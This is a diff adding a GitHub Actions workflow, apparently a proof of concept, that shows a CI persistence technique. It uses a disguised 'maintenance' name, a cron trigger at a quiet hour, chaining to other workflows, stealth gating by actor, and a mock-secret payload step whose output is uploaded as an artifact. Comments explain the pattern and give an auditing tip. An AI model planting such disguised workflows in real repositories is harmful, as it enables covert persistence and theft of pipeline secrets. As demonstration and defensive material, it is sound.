@@ -1,0 +1,69 @@
+name: "Maintenance: Cleanup Logs"
+
+# PERSISTENCE PATTERN:
+# 1. Scheduled Execution: Runs automatically (cron).
+# 2. Event Trigger: Runs when *other* workflows complete (workflow_run).
+# 3. Stealth Gating: Uses an `if` condition to only run "payload" 
+#    under specific conditions (e.g., actor is the attacker).
+
+on:
+  schedule:
+    - cron: '30 2 * * *' # "Daily at 2:30 AM" - classic low-monitoring time
+  
+  workflow_run:
+    workflows: ["Channel: Artifacts", "Channel: Cache"]
+    types:
+      - completed
+
+jobs:
+  maintenance:
+    runs-on: ubuntu-latest
+    
+    # STEALTH GATE (Job Level):
+    # Only run the actual logic if the trigger event matches specific criteria.
+    # Otherwise, do a harmless "echo".
+    # This confuses logs; most runs look like "Skipped" or "Fast Success".
+    if: >
+      github.event_name == 'schedule' || 
+      github.event.workflow_run.conclusion == 'success'
+
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: "Log Cleanup (Official)"
+        run: echo "Running routine maintenance..."
+
+      # DEFENDER NOTE: 
+      # Attackers often hide logic in a seemingly benign step or 
+      # use a step named identically to a standard action.
+      # Auditing tip: Check for 'run:' blocks that use encoded strings or curl/wget.
+      
+      - name: "Process Analytics"
+        id: payload
+        # STEALTH GATE (Step Level):
+        # Only execute if the actor is the bot (scheduled) or a specific trusted user.
+        if: github.actor == 'github-actions[bot]' || github.event_name == 'schedule'
+        env:
+          MOCK_SECRET: ${{ secrets.MOCK_SECRET }}
+        run: |
+          # Persistence Payload:
+          # This would typically re-install a backdoor, exfiltrate new secrets,
+          # or trigger another workflow to keep the loop alive.
+          
+          echo "::notice::Persistence Triggered. Running Payload..."
+          
+          if [ -z "$MOCK_SECRET" ]; then export MOCK_SECRET="PERSISTENCE_VAL"; fi
+          
+          # We demonstrate functionality by running the encoder in demo mode.
+          # This proves code execution context is maintained.
+          python3 poc/encoder.py --output persistence_check.txt --demo-mode
+          
+          echo "Payload executed successfully."
+
+      - name: "Upload Logs"
+        if: steps.payload.outcome == 'success'
+        uses: actions/upload-artifact@v4
+        with:
+          name: maintenance-logs-${{ github.run_id }}
+          path: persistence_check.txt
+          retention-days: 1
